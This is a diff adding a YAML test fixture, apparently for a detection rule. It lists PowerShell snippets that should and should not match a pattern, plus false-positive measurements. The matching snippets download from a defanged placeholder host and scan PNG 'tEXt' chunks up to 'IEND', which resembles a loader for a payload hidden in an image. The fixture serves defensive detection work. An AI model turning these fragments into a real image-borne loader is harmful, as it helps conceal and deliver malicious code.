@@ -1,0 +1,24 @@
+match:
+- ScriptBlockText: '$b = ($c).DownloadData(''files[.]example[.]invalid/a''); if ($t -eq ''tEXt'') { $n++ }; if ($t -eq ''IEND'') { break }'
+- ScriptBlockText: 'irm files[.]example[.]invalid/a -OutFile $path; if ($t -eq ''tEXt'') { $n++ }; if ($t -eq ''IEND'') { break }'
+- ScriptBlockText: 'iwr files[.]example[.]invalid/a -OutFile $path; if ($t -eq ''tEXt'') { $n++ }; if ($t -eq ''IEND'') { break }'
+- ScriptBlockText: 'Invoke-RestMethod files[.]example[.]invalid/a -OutFile $path; if ($t -eq ''tEXt'') { $n++ }; if ($t -eq ''IEND'') { break }'
+- ScriptBlockText: 'Invoke-WebRequest files[.]example[.]invalid/a -OutFile $path; if ($t -eq ''tEXt'') { $n++ }; if ($t -eq ''IEND'') { break }'
+no_match:
+- ScriptBlockText: '$b = [File]::ReadAllBytes($path); if ($t -eq ''tEXt'') { $n++ }; if ($t -eq ''IEND'') { break }'
+- ScriptBlockText: '$b = ($c).DownloadData(''files[.]example[.]invalid/a''); if ($t -eq ''IDAT'') { $n++ }; if ($t -eq ''IEND'') { break }'
+- ScriptBlockText: '$b = ($c).DownloadData(''files[.]example[.]invalid/a''); if ($t -eq ''tEXt'') { $n++ }; if ($t -eq ''IHDR'') { break }'
+- ScriptBlockText: '$form = @{ ''Text'' = $name }; irm files[.]example[.]invalid/a -Body $form; if ($t -eq ''IEND'') { break }'
+measured:
+  date: '2026-12-27'
+  case_texts:
+    matched: 31
+    of: 31
+    what: unpacked code, 0 of 31 as served
+  ordinary_scripts:
+    hits: 0
+    of: 8011
+  ordinary_events:
+    hits: 0
+    of: 302
+  attack_events: none
